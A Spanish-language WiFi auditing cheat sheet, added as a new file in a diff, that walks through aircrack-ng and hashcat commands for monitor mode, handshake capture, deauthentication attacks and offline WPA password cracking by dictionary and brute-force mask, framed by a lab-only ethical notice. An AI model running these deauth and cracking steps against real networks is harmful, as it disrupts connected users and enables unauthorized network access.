@@ -1,0 +1,102 @@
+===========================================================================
+ GUIA DE AUDITORIA WIFI (ENTORNO CONTROLADO / USO ETICO)
+ aircrack-ng + hashcat  -  Resumen practico
+ Proyecto: D:\Proyectos\Auditoria_Wifi
+===========================================================================
+
+>>> AVISO LEGAL / ETICO <<<
+- Audita SOLO redes tuyas o con permiso ESCRITO y explicito.
+- Usa un laboratorio AISLADO: un router viejo tuyo + un dispositivo tuyo.
+- Un ataque de "deauth" afecta a TODOS los conectados a ese AP real
+  (tambien a vecinos si lo haces sobre una red en uso). No lo hagas.
+- Guarda evidencia de que el entorno es controlado si es para un curso.
+
+---------------------------------------------------------------------------
+ 0) QUE FUNCIONA EN CADA SISTEMA
+---------------------------------------------------------------------------
+- Captura + inyeccion (monitor mode, deauth, handshake): LINUX (Kali).
+    * Windows nativo NO sirve para inyectar (no hay aireplay-ng real).
+    * Opciones: Kali en VM con "USB passthrough", Kali Live USB, o dual boot.
+- Crackeo offline del handshake: LINUX o WINDOWS.
+    * hashcat con GPU va EXCELENTE en Windows (a veces mas rapido que en VM).
+    * Flujo comun: CAPTURAR en Linux -> CRACKEAR en Windows con hashcat.
+- Chipsets recomendados para la antena (monitor + inyeccion):
+    Atheros AR9271 | Ralink RT3070/RT5572 | Realtek RTL8812AU
+
+---------------------------------------------------------------------------
+ 1) PONER LA ANTENA EN MODO MONITOR  (Linux)
+---------------------------------------------------------------------------
+ip link                         # ver interfaces (ej: wlan0)
+sudo airmon-ng check kill       # matar procesos que molestan (NetworkManager)
+sudo airmon-ng start wlan0      # crea wlan0mon (modo monitor)
+iwconfig                        # confirmar "Mode:Monitor"
+
+# Alternativa manual:
+sudo ip link set wlan0 down
+sudo iw dev wlan0 set type monitor
+sudo ip link set wlan0 up
+
+---------------------------------------------------------------------------
+ 2) ESCANEAR REDES Y CLIENTES
+---------------------------------------------------------------------------
+sudo airodump-ng wlan0mon
+    # Anota de TU red:  BSSID (MAC del AP), CH (canal), ESSID (nombre)
+    # Abajo veras STATION = clientes conectados a ese AP.
+
+---------------------------------------------------------------------------
+ 3) CAPTURAR EL HANDSHAKE  (fijando canal + BSSID)
+---------------------------------------------------------------------------
+sudo airodump-ng -c <CANAL> --bssid <BSSID> -w captura wlan0mon
+    # Deja esta ventana abierta. Cuando un cliente se (re)conecte
+    # veras arriba a la derecha:  WPA handshake: <BSSID>
+    # Genera archivos: captura-01.cap (y .csv, etc.)
+
+---------------------------------------------------------------------------
+ 4) FORZAR RECONEXION (DEAUTH) -> solo en TU laboratorio
+---------------------------------------------------------------------------
+# En OTRA terminal (deja el airodump del paso 3 corriendo):
+sudo aireplay-ng --deauth 5 -a <BSSID> -c <MAC_CLIENTE> wlan0mon
+    # --deauth 5 = 5 paquetes (no abuses). Al reconectar -> handshake.
+    # Sin -c hace deauth a todos (mas agresivo, evitalo salvo necesidad).
+
+---------------------------------------------------------------------------
+ 5) (OPCIONAL) VERIFICAR / LIMPIAR LA CAPTURA
+---------------------------------------------------------------------------
+sudo aircrack-ng captura-01.cap          # confirma que hay handshake
+# Convertir a formato hashcat (hcx tools):
+hcxpcapngtool -o handshake.hc22000 captura-01.cap
+
+---------------------------------------------------------------------------
+ 6a) CRACKEAR CON AIRCRACK-NG (CPU, diccionario)
+---------------------------------------------------------------------------
+sudo aircrack-ng -w /ruta/diccionario.txt -b <BSSID> captura-01.cap
+    # Diccionario tipico: rockyou.txt
+
+---------------------------------------------------------------------------
+ 6b) CRACKEAR CON HASHCAT (GPU - recomendado, Windows o Linux)
+---------------------------------------------------------------------------
+# Modo 22000 = WPA/WPA2 PMKID/EAPOL
+# Diccionario:
+hashcat -m 22000 handshake.hc22000 rockyou.txt
+# Diccionario + reglas:
+hashcat -m 22000 handshake.hc22000 rockyou.txt -r rules/best64.rule
+# Fuerza bruta por mascara (ej. 8 digitos):
+hashcat -m 22000 handshake.hc22000 -a 3 ?d?d?d?d?d?d?d?d
+# Ver resultado:
+hashcat -m 22000 handshake.hc22000 --show
+
+---------------------------------------------------------------------------
+ 7) DEJAR LA ANTENA COMO ESTABA
+---------------------------------------------------------------------------
+sudo airmon-ng stop wlan0mon
+sudo systemctl start NetworkManager
+
+---------------------------------------------------------------------------
+ MASCARAS HASHCAT (chuleta)
+---------------------------------------------------------------------------
+?d = digito 0-9    ?l = minuscula a-z    ?u = MAYUSCULA A-Z
+?s = simbolo       ?a = todo             ?b = byte 0x00-0xff
+
+===========================================================================
+ FIN. Usa esto solo con fines educativos y en entorno controlado.
+===========================================================================
